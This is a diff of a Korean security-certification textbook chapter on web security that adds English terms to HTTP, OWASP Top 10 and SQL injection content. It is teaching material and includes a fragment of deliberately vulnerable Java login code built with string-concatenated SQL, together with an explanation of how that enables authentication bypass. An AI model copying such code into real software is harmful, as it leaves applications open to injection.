@@ -10,7 +10,7 @@
 
 <p class="book-head">2권 개념+문제집 · PART 06 애플리케이션 보안 · SECTION 23</p>
 <h1>웹 보안</h1>
-<p class="lead">웹 애플리케이션은 누구나 접속할 수 있는 곳에서 사용자 입력을 받아 데이터베이스와 운영체제까지 전달한다. 그래서 웹 취약점의 대부분은 "입력이 코드로 해석된다"(SQL 인젝션, XSS, 명령 삽입)와 "서버가 요청한 사람을 확인하지 않는다"(CSRF, 세션 고정, 접근통제 우회) 두 줄기로 정리된다. 이 장은 공격의 무대인 HTTP를 먼저 해부하고, OWASP Top 10으로 전체 지도를 잡은 뒤, 공격마다 요청·응답 순서도와 주입 전·후 쿼리를 그려 원리와 대책을 따라간다. 마지막으로 접근 로그에서 공격 흔적을 읽는 법과 웹 방화벽의 시각을 다룬다. 실기는 로그 한 줄을 보고 공격 이름과 대책을 쓰는 문제가 거의 매회 나온다.</p>
+<p class="lead">웹 애플리케이션은 누구나 접속할 수 있는 곳에서 사용자 입력을 받아 데이터베이스와 운영체제까지 전달한다. 그래서 웹 취약점(Vulnerability)의 대부분은 "입력이 코드로 해석된다"(SQL 인젝션[SQL Injection], XSS[Cross-Site Scripting], 명령 삽입[OS Command Injection])와 "서버가 요청한 사람을 확인하지 않는다"(CSRF[Cross-Site Request Forgery], 세션 고정[Session Fixation], 접근통제[Access Control] 우회) 두 줄기로 정리된다. 이 장은 공격의 무대인 HTTP(HyperText Transfer Protocol)를 먼저 해부하고, OWASP(Open Worldwide Application Security Project) Top 10으로 전체 지도를 잡은 뒤, 공격마다 요청·응답 순서도와 주입 전·후 쿼리를 그려 원리와 대책을 따라간다. 마지막으로 접근 로그(Access Log)에서 공격 흔적을 읽는 법과 웹 방화벽(WAF, Web Application Firewall)의 시각을 다룬다. 실기는 로그 한 줄을 보고 공격 이름과 대책을 쓰는 문제가 거의 매회 나온다.</p>
 
 <nav class="toc">
 <strong>이 장의 순서</strong>
@@ -32,7 +32,7 @@
 </ol>
 </nav>
 
-<p>범위 안내: 웹 서버(Apache·IIS) 설정 파일의 세부 지시어는 SECTION 22, 시큐어 코딩 보안약점 7개 분류는 SECTION 24, 쿠키 속성의 브라우저 쪽 동작과 동일 출처 정책은 SECTION 13, 로그 파일 관리와 grep·awk 사용법은 SECTION 17에서 다룬다. 여기서는 그 내용을 짧게 가리키기만 하고 공격 원리와 서버 측 대책에 집중한다. 공격 문자열은 탐지와 대책을 설명하는 데 필요한 교과서 수준으로만 보인다.</p>
+<p>범위 안내: 웹 서버(Apache[Apache HTTP Server]·IIS[Internet Information Services]) 설정 파일의 세부 지시어는 SECTION 22, 시큐어 코딩(Secure Coding) 보안약점(Weakness) 7개 분류는 SECTION 24, 쿠키(Cookie) 속성의 브라우저 쪽 동작과 동일 출처 정책(SOP, Same-Origin Policy)은 SECTION 13, 로그 파일 관리와 grep·awk 사용법은 SECTION 17에서 다룬다. 여기서는 그 내용을 짧게 가리키기만 하고 공격 원리와 서버 측 대책에 집중한다. 공격 문자열은 탐지와 대책을 설명하는 데 필요한 교과서 수준으로만 보인다.</p>
 
 <!-- ====================================================== 1 -->
 <h2 id="s1">1. 웹 보안의 지도</h2>
@@ -72,7 +72,7 @@
 <text x="655" y="214" class="t-c t-s">Prepared</text><text x="655" y="232" class="t-c t-s">Statement</text><text x="655" y="250" class="t-c t-s">최소 권한 계정</text>
 <text x="360" y="296" class="t-c t-s">위: 그 계층에서 드러나는 공격 · 가운데: 요청이 지나가는 순서 · 아래: 그 계층에서 거는 대책</text>
 </svg>
-<figcaption><b>그림 23-1</b> 웹 서비스의 계층과 공격·대책의 위치. 공격 대부분은 WAS의 애플리케이션 코드가 입력을 다루는 방식에서 생기고, 피해는 브라우저나 DB에서 드러난다.</figcaption>
+<figcaption><b>그림 23-1</b> 웹 서비스의 계층과 공격·대책의 위치. 공격 대부분은 WAS(Web Application Server)의 애플리케이션 코드가 입력을 다루는 방식에서 생기고, 피해는 브라우저나 DB에서 드러난다.</figcaption>
 </figure>
 
 <p>웹 요청은 브라우저에서 출발해 (웹 방화벽을 거쳐) 웹 서버에 닿고, 웹 서버는 정적 파일을 직접 돌려주거나 동적 요청을 WAS(Web Application Server, JSP·PHP·ASP.NET 등이 실행되는 곳)로 넘긴다. WAS의 코드가 DB에 질의하고 그 결과로 HTML을 만들어 돌려준다. 웹 보안 문제를 볼 때는 "공격자의 입력이 <strong>어디까지 흘러가서 무엇으로 해석되는가</strong>"를 따라가면 된다.</p>
@@ -80,11 +80,11 @@
 <table>
 <thead><tr><th>입력이 도착하는 곳</th><th>그 곳의 해석기</th><th>입력이 코드가 되면</th><th>근본 대책</th></tr></thead>
 <tbody>
-<tr><td>DB</td><td>SQL 파서</td><td>SQL 인젝션</td><td>Prepared Statement(바인딩)</td></tr>
-<tr><td>운영체제 셸</td><td>/bin/sh, cmd.exe</td><td>명령 삽입</td><td>셸을 거치지 않는 API, 허용 목록</td></tr>
-<tr><td>피해자 브라우저</td><td>HTML·자바스크립트 엔진</td><td>XSS</td><td>출력 인코딩, CSP</td></tr>
-<tr><td>파일 시스템</td><td>경로 해석</td><td>경로 조작(디렉터리 트래버설)</td><td>정규화 후 기준 디렉터리 확인, 식별자 매핑</td></tr>
-<tr><td>서버의 HTTP 클라이언트</td><td>URL 해석</td><td>SSRF</td><td>목적지 허용 목록, 내부 대역 차단</td></tr>
+<tr><td>DB</td><td>SQL 파서</td><td>SQL 인젝션</td><td>Prepared Statement(바인딩[Binding])</td></tr>
+<tr><td>운영체제 셸</td><td>/bin/sh, cmd.exe</td><td>명령 삽입</td><td>셸을 거치지 않는 API, 허용 목록(Allowlist)</td></tr>
+<tr><td>피해자 브라우저</td><td>HTML·자바스크립트 엔진</td><td>XSS</td><td>출력 인코딩(Output Encoding), CSP(Content Security Policy)</td></tr>
+<tr><td>파일 시스템</td><td>경로 해석</td><td>경로 조작(Path Traversal, 디렉터리 트래버설)</td><td>정규화 후 기준 디렉터리 확인, 식별자 매핑</td></tr>
+<tr><td>서버의 HTTP 클라이언트</td><td>URL 해석</td><td>SSRF(Server-Side Request Forgery)</td><td>목적지 허용 목록, 내부 대역 차단</td></tr>
 </tbody>
 </table>
 
@@ -98,7 +98,7 @@
 <h2 id="s2">2. HTTP: 요청·응답, 메서드, 상태 코드, 헤더, 쿠키·세션</h2>
 
 <div class="motive"><strong>왜 HTTP부터 보는가</strong>
-HTTP(HyperText Transfer Protocol)는 문서를 가져오기 위해 만든 단순한 <strong>텍스트 기반·요청-응답·무상태</strong> 프로토콜이다. 처음에는 정적 문서를 읽기만 했으므로 "보낸 사람이 누구인지", "입력이 무엇인지"를 따질 필요가 없었다. 그런데 웹이 쇼핑·금융·게시판으로 커지면서 요청에 사용자 입력(파라미터)이 실리고, 로그인 상태를 이어야 했다. 입력은 쿼리스트링·본문·헤더·쿠키 어디에든 실을 수 있고 모두 클라이언트가 마음대로 고칠 수 있다. 상태는 쿠키와 세션 ID라는 덧붙인 장치로 이었다. 웹 공격은 모두 이 두 덧붙임(조작 가능한 입력, 토큰 하나에 기대는 상태 유지)에서 출발한다.
+HTTP(HyperText Transfer Protocol)는 문서를 가져오기 위해 만든 단순한 <strong>텍스트 기반·요청-응답·무상태(Stateless)</strong> 프로토콜이다. 처음에는 정적 문서를 읽기만 했으므로 "보낸 사람이 누구인지", "입력이 무엇인지"를 따질 필요가 없었다. 그런데 웹이 쇼핑·금융·게시판으로 커지면서 요청에 사용자 입력(파라미터)이 실리고, 로그인 상태를 이어야 했다. 입력은 쿼리스트링·본문·헤더·쿠키 어디에든 실을 수 있고 모두 클라이언트가 마음대로 고칠 수 있다. 상태는 쿠키와 세션 ID라는 덧붙인 장치로 이었다. 웹 공격은 모두 이 두 덧붙임(조작 가능한 입력, 토큰 하나에 기대는 상태 유지)에서 출발한다.
 </div>
 
 <h3>요청 메시지의 구조</h3>
@@ -124,7 +124,7 @@ HTTP(HyperText Transfer Protocol)는 문서를 가져오기 위해 만든 단순
 <figcaption><b>그림 23-2</b> 로그인 요청의 HTTP/1.1 메시지. 본문 <code>id=kim01&amp;pw=pass1234</code>는 8 + 1 + 11 = 20바이트이므로 Content-Length가 20이다. 공격자는 이 메시지의 모든 줄을 고칠 수 있다.</figcaption>
 </figure>
 
-<p>HTTP/1.x 메시지는 사람이 읽을 수 있는 텍스트다. 줄 끝은 CR LF(<code>\r\n</code>, 0x0D 0x0A)이고, 헤더와 본문 사이에 빈 줄이 하나 들어간다. 이 구조 때문에 사용자 입력에 CR LF가 섞여 응답 헤더에 그대로 들어가면 공격자가 헤더를 끼워 넣을 수 있다(HTTP 응답 분할, CRLF 인젝션). HTTP/2부터는 같은 의미를 이진 프레임으로 전송하지만 메서드·헤더·상태 코드의 의미는 그대로이므로 시험에서는 HTTP/1.1 텍스트 형식으로 생각하면 된다.</p>
+<p>HTTP/1.x 메시지는 사람이 읽을 수 있는 텍스트다. 줄 끝은 CR LF(<code>\r\n</code>, 0x0D 0x0A)이고, 헤더와 본문 사이에 빈 줄이 하나 들어간다. 이 구조 때문에 사용자 입력에 CR LF가 섞여 응답 헤더에 그대로 들어가면 공격자가 헤더를 끼워 넣을 수 있다(HTTP 응답 분할, CRLF 인젝션). HTTP/2부터는 같은 의미를 이진 프레임으로 전송하지만 메서드·헤더·상태 코드(Status Code)의 의미는 그대로이므로 시험에서는 HTTP/1.1 텍스트 형식으로 생각하면 된다.</p>
 
 <table>
 <thead><tr><th>입력이 실리는 자리</th><th>예</th><th>접근 로그에 남는가</th></tr></thead>
@@ -181,7 +181,7 @@ HTTP(HyperText Transfer Protocol)는 문서를 가져오기 위해 만든 단순
 <figcaption><b>그림 23-4</b> 같은 검색을 GET과 POST로 보낸 경우. GET은 파라미터가 요청 줄에 있어 로그로 공격 문자열을 볼 수 있고, POST는 본문을 따로 기록하지 않는 한 로그만으로는 내용을 알 수 없다.</figcaption>
 </figure>
 
-<p>비밀번호·세션 ID 같은 민감 정보를 GET 쿼리스트링에 넣으면 접근 로그, 프록시 로그, 브라우저 방문 기록, 다른 사이트로 넘어갈 때의 Referer 헤더에 남는다. 그래서 민감 정보는 POST 본문으로 보내고 HTTPS로 암호화한다. POST라고 해서 내용이 숨겨지는 것은 아니다. 평문 HTTP라면 POST 본문도 도청으로 그대로 보인다.</p>
+<p>비밀번호·세션 ID 같은 민감 정보를 GET 쿼리스트링에 넣으면 접근 로그, 프록시 로그, 브라우저 방문 기록, 다른 사이트로 넘어갈 때의 Referer 헤더에 남는다. 그래서 민감 정보는 POST 본문으로 보내고 HTTPS(HTTP over TLS)로 암호화(Encryption)한다. POST라고 해서 내용이 숨겨지는 것은 아니다. 평문(Plaintext) HTTP라면 POST 본문도 도청(Eavesdropping)으로 그대로 보인다.</p>
 
 <h3>메서드와 위험 메서드</h3>
 
@@ -193,11 +193,11 @@ HTTP(HyperText Transfer Protocol)는 문서를 가져오기 위해 만든 단순
 <tr><th>POST</th><td>데이터 제출(폼, 업로드)</td><td>일반적인 쓰기 요청. 본문은 기본 로그에 없다</td></tr>
 <tr><th>HEAD</th><td>GET과 같되 응답 헤더만</td><td>배너·서버 정보 수집에 쓰인다. 접근통제를 GET에만 걸면 HEAD로 우회되는 설정 실수가 있다</td></tr>
 <tr><th>OPTIONS</th><td>지원 메서드 조회(Allow 헤더)</td><td>어떤 위험 메서드가 열려 있는지 알려 주는 정찰 수단</td></tr>
-<tr><th>PUT</th><td>지정한 URI에 자원을 생성·교체</td><td><strong>위험</strong>: 웹 디렉터리에 웹셸을 올릴 수 있다</td></tr>
+<tr><th>PUT</th><td>지정한 URI에 자원을 생성·교체</td><td><strong>위험</strong>: 웹 디렉터리에 웹셸(Web Shell)을 올릴 수 있다</td></tr>
 <tr><th>DELETE</th><td>지정한 자원 삭제</td><td><strong>위험</strong>: 웹 페이지 삭제·변조</td></tr>
-<tr><th>TRACE</th><td>받은 요청을 본문에 그대로 되돌려 줌(루프백 진단)</td><td><strong>위험</strong>: 요청 헤더(쿠키·인증 정보)가 응답 본문에 반사된다. XST(Cross-Site Tracing)</td></tr>
+<tr><th>TRACE</th><td>받은 요청을 본문에 그대로 되돌려 줌(루프백[Loopback] 진단)</td><td><strong>위험</strong>: 요청 헤더(쿠키·인증 정보)가 응답 본문에 반사된다. XST(Cross-Site Tracing)</td></tr>
 <tr><th>CONNECT</th><td>프록시에 터널 연결 요청(HTTPS 중계)</td><td>잘못 열린 프록시가 공격 중계에 악용된다</td></tr>
-<tr><th>PATCH</th><td>자원의 일부 수정</td><td>REST API에서 쓰며, 인가 검사를 메서드마다 걸어야 한다</td></tr>
+<tr><th>PATCH</th><td>자원의 일부 수정</td><td>REST API에서 쓰며, 인가(Authorization) 검사를 메서드마다 걸어야 한다</td></tr>
 </tbody>
 </table>
 </div>
@@ -258,11 +258,11 @@ HTTP(HyperText Transfer Protocol)는 문서를 가져오기 위해 만든 단순
 <tr><td>200</td><td>성공</td><td>공격 문자열이 든 요청에 200이면 차단되지 않고 처리됐다는 뜻. 성공 여부는 응답 크기까지 본다</td></tr>
 <tr><td>301 / 302</td><td>영구 / 임시 이동(Location 헤더)</td><td>로그인 성공 후 302가 흔하다. Location에 사용자 입력을 그대로 쓰면 열린 리다이렉트(open redirect)</td></tr>
 <tr><td>401</td><td>인증이 필요하다(WWW-Authenticate 동반)</td><td>이름과 달리 "인증되지 않음"이다. 반복되면 HTTP 인증 무차별 대입</td></tr>
-<tr><td>403</td><td>인증 여부와 무관하게 접근 금지</td><td>권한 없음, 디렉터리 리스팅 차단, WAF 차단 응답으로 흔하다</td></tr>
+<tr><td>403</td><td>인증 여부와 무관하게 접근 금지</td><td>권한 없음, 디렉터리 리스팅(Directory Listing) 차단, WAF 차단 응답으로 흔하다</td></tr>
 <tr><td>404</td><td>자원 없음</td><td>짧은 시간에 수많은 404 = 취약 경로를 찾는 스캐닝</td></tr>
 <tr><td>405</td><td>그 메서드는 허용되지 않음</td><td>PUT·DELETE를 막아 두면 이 코드가 돌아온다</td></tr>
 <tr><td>500</td><td>서버 내부 오류</td><td>작은따옴표 하나에 500이 나면 SQL 쿼리가 깨졌다는 뜻(인젝션 가능성)</td></tr>
-<tr><td>503</td><td>일시적 서비스 불가</td><td>과부하·DoS의 결과로 나타난다</td></tr>
+<tr><td>503</td><td>일시적 서비스 불가</td><td>과부하·DoS(Denial of Service)의 결과로 나타난다</td></tr>
 </tbody>
 </table>
 
@@ -277,7 +277,7 @@ HTTP(HyperText Transfer Protocol)는 문서를 가져오기 위해 만든 단순
 <tr><th>Referer</th><td>요청</td><td>이 요청을 일으킨 이전 페이지 주소</td><td>CSRF 보조 검증에 쓰지만 생략·위조될 수 있다. URL의 민감 정보가 외부로 샌다</td></tr>
 <tr><th>Cookie / Set-Cookie</th><td>요청 / 응답</td><td>쿠키 전송 / 발급</td><td>세션 ID 탈취 대상. Secure·HttpOnly·SameSite(SECTION 13)</td></tr>
 <tr><th>Authorization</th><td>요청</td><td>인증 정보(Basic, Bearer 토큰)</td><td>Basic은 Base64 인코딩일 뿐 암호화가 아니다</td></tr>
-<tr><th>Content-Type</th><td>양쪽</td><td>본문의 MIME 형식</td><td>업로드 검증에 이 값만 믿으면 위조로 우회된다</td></tr>
+<tr><th>Content-Type</th><td>양쪽</td><td>본문의 MIME(Multipurpose Internet Mail Extensions) 형식</td><td>업로드 검증에 이 값만 믿으면 위조로 우회된다</td></tr>
 <tr><th>Location</th><td>응답</td><td>이동할 주소(3xx)</td><td>열린 리다이렉트, CRLF 인젝션 지점</td></tr>
 <tr><th>Server / X-Powered-By</th><td>응답</td><td>서버·언어 제품과 버전</td><td>정보 노출. 제거하거나 최소화한다</td></tr>
 <tr><th>X-Forwarded-For</th><td>요청</td><td>프록시를 거치기 전 원래 클라이언트 IP</td><td>클라이언트가 위조할 수 있다. 신뢰하는 프록시가 붙인 값만 믿는다</td></tr>
@@ -311,7 +311,7 @@ HTTP(HyperText Transfer Protocol)는 문서를 가져오기 위해 만든 단순
 <figcaption><b>그림 23-7</b> 세션 기반 상태 유지. 서버는 ④의 요청자가 kim01인지를 오직 쿠키의 세션 ID로 판단한다. 세션 ID를 훔치거나(하이재킹) 미리 심어 두는(고정) 공격이 여기서 나온다.</figcaption>
 </figure>
 
-<p>쿠키 속성(Expires·Max-Age, Domain, Path, Secure, HttpOnly, SameSite)의 브라우저 쪽 동작은 SECTION 13에서 다뤘다. 이 장에서 필요한 것은 세 가지다. <strong>HttpOnly</strong>는 XSS가 일어나도 스크립트가 세션 쿠키를 읽지 못하게 하고, <strong>Secure</strong>는 평문 HTTP로 쿠키가 나가지 않게 하며, <strong>SameSite</strong>는 다른 사이트에서 시작한 요청에 쿠키가 실리지 않게 해 CSRF를 완화한다. 세 속성 모두 공격 자체를 없애지 않고 피해를 줄이는 보조 대책이다.</p>
+<p>쿠키 속성(Expires·Max-Age, Domain, Path, Secure, HttpOnly, SameSite)의 브라우저 쪽 동작은 SECTION 13에서 다뤘다. 이 장에서 필요한 것은 세 가지다. <strong>HttpOnly</strong>는 XSS가 일어나도 스크립트가 세션 쿠키(Session Cookie)를 읽지 못하게 하고, <strong>Secure</strong>는 평문 HTTP로 쿠키가 나가지 않게 하며, <strong>SameSite</strong>는 다른 사이트에서 시작한 요청에 쿠키가 실리지 않게 해 CSRF를 완화한다. 세 속성 모두 공격 자체를 없애지 않고 피해를 줄이는 보조 대책이다.</p>
 
 <div class="trap"><strong>시험 함정</strong>
 <ul>
@@ -319,7 +319,7 @@ HTTP(HyperText Transfer Protocol)는 문서를 가져오기 위해 만든 단순
 <li>위험 메서드로 꼽히는 것은 PUT, DELETE, TRACE(점검 기준에 따라 CONNECT, OPTIONS 포함)다. HEAD는 위험 메서드로 분류하지 않는 것이 일반적이다.</li>
 <li>POST는 파라미터를 본문에 실을 뿐 암호화하지 않는다. 도청을 막는 것은 HTTPS다.</li>
 <li>TRACE를 이용해 HttpOnly 쿠키를 읽는 공격은 XSS가 아니라 <strong>XST</strong>(Cross-Site Tracing)라는 이름으로 묻는다.</li>
-<li>HTTP는 무상태다. "HTTP가 연결을 유지하므로 상태를 기억한다"는 틀린 말이다. HTTP/1.1의 지속 연결(keep-alive)은 TCP 연결을 재사용할 뿐 사용자 상태와는 관계없다.</li>
+<li>HTTP는 무상태다. "HTTP가 연결을 유지하므로 상태를 기억한다"는 틀린 말이다. HTTP/1.1의 지속 연결(keep-alive)은 TCP(Transmission Control Protocol) 연결을 재사용할 뿐 사용자 상태와는 관계없다.</li>
 </ul>
 </div>
 
@@ -337,13 +337,13 @@ HTTP(HyperText Transfer Protocol)는 문서를 가져오기 위해 만든 단순
 <rect x="20" y="68" width="250" height="24" rx="4" class="bx-plain"/><text x="30" y="85" class="t-sk">A2 취약한 인증</text>
 <rect x="20" y="96" width="250" height="24" rx="4" class="bx-plain"/><text x="30" y="113" class="t-sk">A3 민감한 데이터 노출</text>
 <rect x="20" y="124" width="250" height="24" rx="4" class="bx-plain"/><text x="30" y="141" class="t-sk">A4 XML 외부 개체(XXE)</text>
-<rect x="20" y="152" width="250" height="24" rx="4" class="bx-plain"/><text x="30" y="169" class="t-sk">A5 취약한 접근 통제</text>
+<rect x="20" y="152" width="250" height="24" rx="4" class="bx-plain"/><text x="30" y="169" class="t-sk">A5 취약한 접근통제</text>
 <rect x="20" y="180" width="250" height="24" rx="4" class="bx-plain"/><text x="30" y="197" class="t-sk">A6 잘못된 보안 구성</text>
 <rect x="20" y="208" width="250" height="24" rx="4" class="bx-plain"/><text x="30" y="225" class="t-sk">A7 크로스 사이트 스크립팅(XSS)</text>
 <rect x="20" y="236" width="250" height="24" rx="4" class="bx-plain"/><text x="30" y="253" class="t-sk">A8 안전하지 않은 역직렬화</text>
 <rect x="20" y="264" width="250" height="24" rx="4" class="bx-plain"/><text x="30" y="281" class="t-sk">A9 알려진 취약점이 있는 구성요소</text>
 <rect x="20" y="292" width="250" height="24" rx="4" class="bx-plain"/><text x="30" y="309" class="t-sk">A10 불충분한 로깅과 모니터링</text>
-<rect x="420" y="40" width="280" height="24" rx="4" class="bx-proc"/><text x="430" y="57" class="t-sk">A01 접근 통제 실패</text>
+<rect x="420" y="40" width="280" height="24" rx="4" class="bx-proc"/><text x="430" y="57" class="t-sk">A01 접근통제 실패</text>
 <rect x="420" y="68" width="280" height="24" rx="4" class="bx-proc"/><text x="430" y="85" class="t-sk">A02 암호화 실패</text>
 <rect x="420" y="96" width="280" height="24" rx="4" class="bx-proc"/><text x="430" y="113" class="t-sk">A03 인젝션 (XSS 포함)</text>
 <rect x="420" y="124" width="280" height="24" rx="4" class="bx-key"/><text x="430" y="141" class="t-sk">A04 안전하지 않은 설계 (신규)</text>
@@ -363,7 +363,7 @@ HTTP(HyperText Transfer Protocol)는 문서를 가져오기 위해 만든 단순
 <path d="M270 248L420 248" class="ln-thin"/>
 <path d="M270 276L420 192" class="ln-thin"/>
 <path d="M270 304L420 276" class="ln-thin"/>
-<text x="360" y="338" class="t-c t-s">굵은 선: 접근 통제 5위 → 1위, XSS → 인젝션 통합 · 노란 상자: 2021판 신설 범주</text>
+<text x="360" y="338" class="t-c t-s">굵은 선: 접근통제 5위 → 1위, XSS → 인젝션 통합 · 노란 상자: 2021판 신설 범주</text>
 </svg>
 <figcaption><b>그림 23-8</b> OWASP Top 10의 2017판과 2021판 대응. 범주 이름의 우리말 번역은 자료마다 조금씩 다르므로 영문 원어와 함께 기억한다.</figcaption>
 </figure>
@@ -372,14 +372,14 @@ HTTP(HyperText Transfer Protocol)는 문서를 가져오기 위해 만든 단순
 <table>
 <thead><tr><th>2021판</th><th>영문</th><th>들어가는 대표 취약점</th><th>2017판과의 관계</th></tr></thead>
 <tbody>
-<tr><td>A01</td><td>Broken Access Control</td><td>IDOR(다른 사람 번호로 조회), 강제 브라우징, 경로 조작, CSRF, 권한 상승</td><td>A5에서 1위로 상승</td></tr>
+<tr><td>A01</td><td>Broken Access Control</td><td>IDOR(Insecure Direct Object Reference, 다른 사람 번호로 조회), 강제 브라우징(Forced Browsing), 경로 조작, CSRF, 권한 상승(Privilege Escalation)</td><td>A5에서 1위로 상승</td></tr>
 <tr><td>A02</td><td>Cryptographic Failures</td><td>평문 전송, 약한 알고리즘, 평문 비밀번호 저장</td><td>A3 "민감한 데이터 노출"을 원인(암호 실패) 중심으로 개명</td></tr>
-<tr><td>A03</td><td>Injection</td><td>SQL·OS 명령·LDAP 인젝션, <strong>XSS</strong></td><td>A1 + A7(XSS) 통합, 1위 → 3위</td></tr>
+<tr><td>A03</td><td>Injection</td><td>SQL·OS 명령·LDAP(Lightweight Directory Access Protocol) 인젝션, <strong>XSS</strong></td><td>A1 + A7(XSS) 통합, 1위 → 3위</td></tr>
 <tr><td>A04</td><td>Insecure Design</td><td>설계 단계의 결함(비밀번호 찾기 질문만으로 재설정 등)</td><td>신규</td></tr>
-<tr><td>A05</td><td>Security Misconfiguration</td><td>기본 계정, 디렉터리 리스팅, 상세 오류 노출, 불필요 메서드, <strong>XXE</strong></td><td>A6 + A4(XXE) 통합</td></tr>
+<tr><td>A05</td><td>Security Misconfiguration</td><td>기본 계정, 디렉터리 리스팅, 상세 오류 노출, 불필요 메서드, <strong>XXE(XML External Entity)</strong></td><td>A6 + A4(XXE) 통합</td></tr>
 <tr><td>A06</td><td>Vulnerable and Outdated Components</td><td>패치하지 않은 라이브러리·프레임워크</td><td>A9 개명</td></tr>
 <tr><td>A07</td><td>Identification and Authentication Failures</td><td>무차별 대입 허용, 세션 고정, 약한 비밀번호 정책</td><td>A2 개명</td></tr>
-<tr><td>A08</td><td>Software and Data Integrity Failures</td><td>서명 검증 없는 업데이트, CI/CD 오염, <strong>안전하지 않은 역직렬화</strong></td><td>신규(A8 역직렬화 흡수)</td></tr>
+<tr><td>A08</td><td>Software and Data Integrity Failures</td><td>서명 검증 없는 업데이트, CI/CD 오염, <strong>안전하지 않은 역직렬화(Insecure Deserialization)</strong></td><td>신규(A8 역직렬화 흡수)</td></tr>
 <tr><td>A09</td><td>Security Logging and Monitoring Failures</td><td>로그 미기록, 탐지·경보 부재</td><td>A10 개명</td></tr>
 <tr><td>A10</td><td>Server-Side Request Forgery</td><td>SSRF</td><td>신규</td></tr>
 </tbody>
@@ -390,23 +390,23 @@ HTTP(HyperText Transfer Protocol)는 문서를 가져오기 위해 만든 단순
 
 <div class="trap"><strong>시험 함정</strong>
 <ul>
-<li>2021판 1위는 <strong>접근 통제 실패</strong>다. 인젝션은 2017판까지 1위였다가 2021판에서 3위가 되었다.</li>
+<li>2021판 1위는 <strong>접근통제 실패</strong>다. 인젝션은 2017판까지 1위였다가 2021판에서 3위가 되었다.</li>
 <li>2021판에는 XSS가 독립 범주로 없다. 인젝션(A03)에 들어갔다. "2021판에 XSS가 7위"라는 보기는 틀린 것이다.</li>
-<li>2021판 신설 범주는 안전하지 않은 설계(A04), 소프트웨어·데이터 무결성 실패(A08), SSRF(A10) 세 개다.</li>
-<li>CSRF는 2013판까지 독립 범주였고 2017판부터 Top 10 범주 이름에서 빠졌다. 2021판에서는 접근 통제 실패의 대표 취약점 목록에 들어 있다.</li>
+<li>2021판 신설 범주는 안전하지 않은 설계(A04), 소프트웨어·데이터 무결성(Integrity) 실패(A08), SSRF(A10) 세 개다.</li>
+<li>CSRF는 2013판까지 독립 범주였고 2017판부터 Top 10 범주 이름에서 빠졌다. 2021판에서는 접근통제 실패의 대표 취약점 목록에 들어 있다.</li>
 <li>OWASP Top 10은 <strong>표준이나 인증 기준이 아니라 인식 제고용 문서</strong>다. 국내 공공기관 개발 보안의 기준은 행정안전부 소프트웨어 보안약점 진단가이드(SECTION 24)다.</li>
 </ul>
 </div>
 
 <div class="tip"><strong>최신판에 대하여</strong>
-OWASP는 2025년 11월에 2025판을 공개했다. 접근 통제 실패가 계속 1위이고, SSRF는 접근 통제 실패에 흡수되었으며, 소프트웨어 공급망 실패와 예외 상황 처리 미흡이 새 범주로 들어갔다. 출제 기준과 시중 자료가 아직 2017판·2021판 중심이므로 이 책은 두 판의 대응을 기본으로 삼고, 2025판은 이 변화만 알아 둔다.
+OWASP는 2025년 11월에 2025판을 공개했다. 접근통제 실패가 계속 1위이고, SSRF는 접근통제 실패에 흡수되었으며, 소프트웨어 공급망 실패와 예외 상황 처리 미흡이 새 범주로 들어갔다. 출제 기준과 시중 자료가 아직 2017판·2021판 중심이므로 이 책은 두 판의 대응을 기본으로 삼고, 2025판은 이 변화만 알아 둔다.
 </div>
 
 <!-- ====================================================== 4 -->
 <h2 id="s4">4. SQL 인젝션</h2>
 
 <div class="motive"><strong>왜 생겼나 — 무엇이 해결했나 — 무엇이 남았나</strong>
-초기 웹 프로그램은 사용자 입력을 <strong>문자열 이어 붙이기</strong>로 SQL 문장에 넣었다. 코드는 짧고 직관적이었지만, DB는 받은 문자열 전체를 한 번에 파싱하므로 입력 안의 작은따옴표·주석·키워드가 "데이터"가 아니라 "SQL 문법"으로 해석되었다. 처음 나온 대책은 위험 문자를 걸러 내거나 이스케이프하는 것이었으나, DB마다 문법이 다르고 인코딩을 바꾸면 우회되어 완전하지 않았다. 근본 해결은 <strong>Prepared Statement(매개변수화 쿼리)</strong>다. SQL 구조를 먼저 확정하고 입력은 나중에 값으로만 묶으므로 입력이 문법을 바꿀 수 없다. 그래도 테이블 이름·정렬 컬럼처럼 바인딩할 수 없는 자리, 저장 프로시저 안의 동적 SQL, ORM의 원시 쿼리 기능에는 문제가 남아 허용 목록 검증과 DB 계정 최소 권한을 함께 쓴다.
+초기 웹 프로그램은 사용자 입력을 <strong>문자열 이어 붙이기</strong>로 SQL 문장에 넣었다. 코드는 짧고 직관적이었지만, DB는 받은 문자열 전체를 한 번에 파싱하므로 입력 안의 작은따옴표·주석·키워드가 "데이터"가 아니라 "SQL 문법"으로 해석되었다. 처음 나온 대책은 위험 문자를 걸러 내거나 이스케이프하는 것이었으나, DB마다 문법이 다르고 인코딩을 바꾸면 우회되어 완전하지 않았다. 근본 해결은 <strong>Prepared Statement(매개변수화 쿼리)</strong>다. SQL 구조를 먼저 확정하고 입력은 나중에 값으로만 묶으므로 입력이 문법을 바꿀 수 없다. 그래도 테이블 이름·정렬 컬럼처럼 바인딩할 수 없는 자리, 저장 프로시저 안의 동적 SQL, ORM의 원시 쿼리 기능에는 문제가 남아 허용 목록 검증과 DB 계정 최소 권한(Least Privilege)을 함께 쓴다.
 </div>
 
 <h3>원리: 입력이 쿼리의 구조를 바꾼다</h3>
@@ -421,7 +421,7 @@ if (rs.next()) { session.setAttribute("user", rs.getString("id")); }   // 한 �
 <li>1~2행: 요청 파라미터를 아무 검증 없이 받는다. 이 값은 공격자가 정한다.</li>
 <li>3행: 입력을 작은따옴표 사이에 이어 붙인다. 입력 안에 작은따옴표가 있으면 문자열이 거기서 닫힌다.</li>
 <li>4행: 완성된 문자열 전체가 DB로 가서 그때 비로소 파싱된다. DB는 어디까지가 개발자가 쓴 부분인지 모른다.</li>
-<li>5행: "결과가 한 행 이상이면 성공"이라는 판정 방식이 인증 우회를 가능하게 한다. 결과의 첫 행이 관리자 계정이면 관리자로 로그인된다.</li>
+<li>5행: "결과가 한 행 이상이면 성공"이라는 판정 방식이 인증 우회(Authentication Bypass)를 가능하게 한다. 결과의 첫 행이 관리자 계정이면 관리자로 로그인된다.</li>
 </ul>
 
 <figure class="fig">
@@ -497,7 +497,7 @@ if (rs.next()) { session.setAttribute("user", rs.getString("id")); }   // 한 �
 
 <p>작은따옴표 하나를 넣었을 때 DB 오류가 나면 "입력이 따옴표로 감싼 문자열 안에 이어 붙여진다"는 사실이 드러난다. 대책은 Prepared Statement와 함께 <strong>사용자에게는 일반화된 오류 페이지만</strong> 보여 주고 상세 오류는 서버 로그에만 남기는 것이다.</p>
 
